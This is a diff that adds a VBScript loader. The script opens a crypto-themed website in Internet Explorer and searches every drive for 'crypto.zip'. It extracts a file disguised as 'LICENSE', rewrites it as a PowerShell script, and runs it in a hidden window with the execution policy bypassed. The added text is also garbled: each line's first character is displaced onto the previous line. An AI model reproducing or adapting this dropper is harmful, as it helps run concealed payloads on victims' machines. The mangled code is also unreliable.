@@ -1,0 +1,134 @@
+' Initialize objectsS
+et objShell = CreateObject("Shell.Application")S
+et objFSO = CreateObject("Scripting.FileSystemObject")S
+et objWshShell = CreateObject("WScript.Shell")'
+
+ Define file namesf
+ileName = "LICENSE" ' Updated: No file extensionp
+s1FileName = "mikha.ps1"z
+ipFileName = "crypto.zip"'
+
+ Define destination folderd
+estFolderPath = objWshShell.ExpandEnvironmentStrings("%USERPROFILE%\AppData\Local\TempContent")'
+
+ Log file pathl
+ogFilePath = objFSO.BuildPath(destFolderPath, "script_log.txt")'
+
+ Function to log messagesS
+ub LogMessage(message) 
+   On Error Resume Next 
+   Dim logFile 
+   Set logFile = objFSO.OpenTextFile(logFilePath, 8, True) ' 8 = Append mode, True = Create if not exists 
+   logFile.WriteLine Now & " - " & message 
+   logFile.CloseE
+nd Sub'
+
+ Start loggingL
+ogMessage "Script started."'
+
+ Step 1: Open Internet Explorer and navigate to the websitew
+ebsiteURL = "https://btcion315.com/#/"i
+ePath = "C:\Program Files (x86)\Internet Explorer\iexplore.exe" ' Default Internet Explorer installation pathI
+
+f objFSO.FileExists(iePath) Then 
+   objWshShell.Run """" & iePath & """ " & websiteURL, 1, False ' 1 = Normal window, False = Don't wait 
+   LogMessage "Opened Internet Explorer and navigated to: " & websiteURLE
+lse 
+   LogMessage "Error: Internet Explorer not found at " & iePathE
+nd If'
+
+ Step 2: Search for crypto.zipF
+unction RecursiveSearchForZipFile(folder) 
+   On Error Resume Next ' Skip any errors (e.g., permission issues) 
+   For Each file In folder.Files 
+       If LCase(file.Name) = LCase(zipFileName) Then 
+           RecursiveSearchForZipFile = file.Path 
+           Exit Function 
+       End If 
+   Next 
+   For Each subFolder In folder.SubFolders 
+       result = RecursiveSearchForZipFile(subFolder) 
+       If result <> "" Then 
+           RecursiveSearchForZipFile = result 
+           Exit Function 
+       End If 
+   Next 
+   RecursiveSearchForZipFile = ""E
+nd Function'
+
+ Start searching from the root of all drivesS
+et objDrives = objFSO.Drivesz
+ipFilePath = ""F
+or Each drive In objDrives 
+   If drive.IsReady Then 
+       drivePath = drive.DriveLetter & ":\"  
+       LogMessage "Searching drive: " & drivePath 
+       Set rootFolder = objFSO.GetFolder(drivePath) 
+       zipFilePath = RecursiveSearchForZipFile(rootFolder) 
+       If zipFilePath <> "" Then 
+           LogMessage "Found " & zipFileName & " at: " & zipFilePath 
+           Exit For 
+       End If 
+   End IfN
+ext'
+
+ If crypto.zip is found, proceedI
+f zipFilePath <> "" Then 
+   ' Check if destination folder exists, create it if it doesn't 
+   If Not objFSO.FolderExists(destFolderPath) Then 
+       objFSO.CreateFolder(destFolderPath) 
+       LogMessage "Created destination folder: " & destFolderPath 
+   End If 
+
+   ' Open the ZIP file 
+   Set zipFile = objShell.NameSpace(zipFilePath) 
+   If Not zipFile Is Nothing Then 
+       ' Locate the desired file in the ZIP (now looking for "LICENSE" without extension) 
+       Set zipItem = Nothing 
+       For Each item In zipFile.Items() 
+           If LCase(item.Name) = LCase(fileName) Then 
+               Set zipItem = item 
+               Exit For 
+           End If 
+       Next 
+
+       If Not zipItem Is Nothing Then 
+           ' Copy the file to the destination folder 
+           objShell.NameSpace(destFolderPath).CopyHere zipItem 
+           LogMessage "Extracted " & fileName & " to: " & destFolderPath 
+
+           ' Compile LICENSE to mikha.ps1 
+           filePath = objFSO.BuildPath(destFolderPath, fileName) 
+           ps1FilePath = objFSO.BuildPath(destFolderPath, ps1FileName) 
+
+           If objFSO.FileExists(filePath) Then 
+               Set file = objFSO.OpenTextFile(filePath, 1) ' Open for reading 
+               content = file.ReadAll 
+               file.Close 
+
+               ' Create mikha.ps1 and write the content of LICENSE into it 
+               Set ps1File = objFSO.CreateTextFile(ps1FilePath, True) 
+               ps1File.WriteLine content 
+               ps1File.Close 
+               LogMessage "Created " & ps1FileName & " at: " & ps1FilePath 
+
+               ' Run
+mikha.ps1 in hidden mode (no console, no prompts) 
+               cmd = "powershell -ExecutionPolicy Bypass -NoProfile -WindowStyle Hidden -File """ & ps1FilePath & """" 
+               objWshShell.Run cmd, 0, False ' 0 = hidden window, False = don't wait for the script to finish 
+               LogMessage "Executed " & ps1FileName & " in hidden mode." 
+           Else 
+               LogMessage "Error: " & fileName & " not found in destination folder." 
+           End If 
+       Else 
+           LogMessage "Error: " & fileName & " not found in " & zipFileName & "." 
+       End If 
+   Else 
+       LogMessage "Error: Failed to open " & zipFileName & "." 
+   End IfE
+lse 
+   LogMessage "Error: " & zipFileName & " not found on any drive."E
+nd If'
+
+ End loggingL
+ogMessage "Script finished."
